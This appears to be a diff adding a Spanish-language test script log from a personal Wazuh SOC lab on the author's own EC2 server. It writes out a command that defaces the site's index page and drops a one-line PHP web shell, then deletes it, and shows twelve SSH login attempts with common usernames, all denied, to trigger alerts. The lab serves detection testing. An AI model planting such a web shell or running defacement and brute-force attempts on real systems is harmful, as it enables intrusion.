@@ -1,0 +1,17 @@
+### 04-pruebas-agente.sh  2026-11-27 21:44:09  región=us-east-1
+== Prueba 1: integridad de archivos (alguien modifica el sitio y sube una web shell falsa)
+$ ssh -i /home/tony/.ssh/soc-wazuh-kp.pem -o StrictHostKeyChecking=accept-new ec2-user@13.220.174.137 sudo sh -c 'echo "<h1>SITIO DEFACEADO</h1>" > /var/www/html/index.html; echo "<?php system(\$_GET[c]); ?>" > /var/www/html/shell.php; rm -f /var/www/html/shell.php'
+== Prueba 2: fuerza bruta SSH (usuarios inexistentes, 12 intentos desde mi equipo)
+admin@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+root@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+oracle@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+test@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+ubuntu@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+postgres@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+ftpuser@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+guest@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+git@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+deploy@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+backup@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+user@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+== Listo: espera ~1 minuto y revisa Security events en el dashboard.
